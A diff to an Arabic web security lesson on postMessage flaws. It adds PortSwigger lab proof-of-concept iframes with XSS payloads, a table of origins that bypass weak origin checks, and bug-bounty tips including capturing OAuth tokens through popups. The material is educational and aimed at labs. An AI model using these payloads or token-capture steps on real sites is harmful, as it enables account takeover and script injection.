@@ -100,10 +100,45 @@ window.addEventListener("message", (event) => {
 - في `DevTools -> Sources` على مختبرك المحلي (`LAB-014`) ابحث عن: `addEventListener("message"`, `window.onmessage`, `.postMessage(`.
 - افحص كل مستمع بالترتيب: (1) هل يتحقق من `event.origin`؟ (2) هل المطابقة حرفية تامة؟ (3) هل يتحقق من نوع ومخطط `event.data`؟ (4) أين يذهب `event.data`؟ (5) إذا كان `targetOrigin` يساوي `"*"` فهل الرسالة حساسة حقًا؟
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية وكود الـ `PoC` الخام (`LAB-014` — `PortSwigger`)
 
-1. راجع بند `3.5.5` في `OWASP ASVS 5.0.0` (`SRC-0025`) ومرجع `MDN` (`SRC-0022`).
-2. ابحث في مشروع `JS` تجريبي محلي عن `addEventListener("message"` وطبّق قائمة التحقق الخماسية أعلاه.
+1. **قالب `Exploit Server` لاختبار `DOM XSS via web messages` داخل المختبر:**
+
+```html
+<!-- افتحه كصفحة خارجية (Cross-Origin) لإرسال رسالة إلى iframe الهدف: -->
+<iframe
+  src="https://LAB_HOST.web-security-academy.net/"
+  onload="this.contentWindow.postMessage('<img src=1 onerror=alert(1)>', '*')">
+</iframe>
+
+<!-- حالة أخرى: عندما يتوقع المستمع JSON.parse(event.data) وحقل type = load-channel: -->
+<iframe
+  src="https://LAB_HOST.web-security-academy.net/"
+  onload="this.contentWindow.postMessage(JSON.stringify({type:'load-channel',url:'javascript:alert(1)'}), '*')">
+</iframe>
+```
+
+2. **مصفوفة تجاوز فحوص `event.origin` الضعيفة في الواقع:**
+
+| الكود الهش في التطبيق | نطاق الاستغلال الذي يمر من الفحص |
+|---|---|
+| `e.origin.indexOf("target.com") > -1` | `https://target.com.evil.invalid` أو `https://evil.invalid/?target.com` |
+| `e.origin.endsWith("target.com")` | `https://evil-target.com` (غياب النقطة البادئة `".target.com"`) |
+| `e.origin.match(/target\.com/)` | `https://targetXcom.evil.invalid` أو `https://target.com.evil.invalid` |
+| `e.origin === "null"` مسموح | إرسال الرسالة من `<iframe sandbox="allow-scripts" srcdoc="...">` |
+
+3. **سير عمل الفحص عبر `DOM Invader` في `Burp Browser`:**
+   - فعّل **`Web messages`** داخل `DOM Invader` + **`Spoof origin`** وتصفح التطبيق؛ سيعرض لك تلقائيًا **كل `message` listener** و**Trace Stack** للدالة المستقبلة، ويخبرك إن كانت القيمة تصل إلى `innerHTML` أو `eval` أو `location.href`!
+   - ابحث يدويًا أيضًا عن `addEventListener("message"` في ملفات `JS` الكبيرة باستخدام **`DevTools → Global Search`**.
+   - لا تنسَ الطرف الآخر (**`Sender`**): افتح صفحة `Exploit Server` تحوي مستمعًا يلتقط `window.addEventListener("message", e => console.log(e.data))` وافتح الهدف كـ `popup` (`window.open`) لمعرفة هل يُرسل لك رموزًا حساسة بـ `targetOrigin: "*"`!
+4. **تقارير `HackerOne` حقيقية لدراسة الأثر:** [HackerOne #398054](https://hackerone.com/reports/398054) (سلسلة `postMessage` إلى أثر قابل للتنفيذ) · [Automattic #2371019](https://hackerone.com/reports/2371019) (استغلال مستمع `Web Message`). لاحظ كيف يُقدَّم ملف `HTML` مستقل يعمل بضغطة واحدة لإعادة الإنتاج!
+5. **قائمة الصيّاد السريعة (`60-Second Checklist`) وسلاسل `OAuth`/`Popup`:**
+   - **راقب صفحات `OAuth Callback` وأدوات الدفع والدردشة (`Intercom`, `Zendesk`, `Stripe`):** هي أكثر الصفحات تسجيلًا لـ `message` listeners.
+   - **اختبر حذف `X-Frame-Options` / `frame-ancestors`؟** إذا منعت الصفحة التضمين داخل `<iframe>` (بسبب `Clickjacking` headers)، فلا تستسلم! استخدم **`window.open("https://target.invalid/...")`** كـ `popup` واحتفظ بمرجع النافذة `let w = window.open(...)` ثم أرسل `w.postMessage(...)` بعد مهلة `setTimeout`!
+   - **تسريب رمز `OAuth` عبر `Sender`:** بعض صفحات `/callback` ترسل `{access_token: "..."}` عبر `window.opener.postMessage(data, "*")`؛ هنا تفتح صفحة الضحية عبر `window.open` من نطاقك وتلتقط الرمز مباشرةً عند عودة الـ `IdP`!
+   - **خدعة السلسلة (`postMessage` + `Redirect` + `DOM Sink`):** عندما تجد مستمعًا يعيد التحقق بـ `endsWith(".target.com")`، فتّش عن أي نطاق فرعي مصاب بـ `XSS` أو `Subdomain Takeover` أو `user-content` (`LSN-047`) لتمرير الأصل؛ أما إذا قبل المستمع `JSON` به حقل `action` فافحص جميع الحالات في `switch(data.action)` لأن كثيرًا منها يضم مسار `debug` أو `redirect` منسيًا لا يُستدعى في الواجهة العادية!
+
+## المختبر ورابطه وطريقة تشغيله
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -127,11 +162,11 @@ window.addEventListener("message", (event) => {
 
 ## مصادر مرجعية محققة
 
-- `SRC-0022`: [MDN — Window.postMessage()](http://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage).
+- `SRC-0022`: [MDN — Window.postMessage()](https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage).
 - `SRC-0025`: [OWASP ASVS 5.0.0](https://asvs.owasp.org/) (`3.5.5`).
 - `SRC-0031`: [OWASP DOM based XSS Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/DOM_based_XSS_Prevention_Cheat_Sheet).
 - `SRC-0063`: [PortSwigger Web Security Academy](https://portswigger.net/web-security/all-materials).
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) كتابة `Sender` و`Receiver` آمنين متوافقين مع `ASVS 3.5.5`، (2) اكتشاف 3 عيوب في مستمع `postMessage` غير مألوف، (3) التفريق بين `targetOrigin: "*"` لبيانات حساسة وعامة، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبرين على الأقل من **`Web Messages`** في [LAB-014](../../../02_labs/remote/LAB-014/brief.md) (`Solved`) — أحدهما `JSON.parse` أو `JavaScript URL` — وحفظ كود `HTML PoC` الكامل، (2) رصد `event.origin` الضعيف عبر `DOM Invader` وتصنيف تجاوزات `indexOf`/`endsWith`/`null`، (3) كتابة تقرير موجز يتجنب التبليغ عن `"*"` غير الحساس *(كود `ASVS 3.5.5` الآمن إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
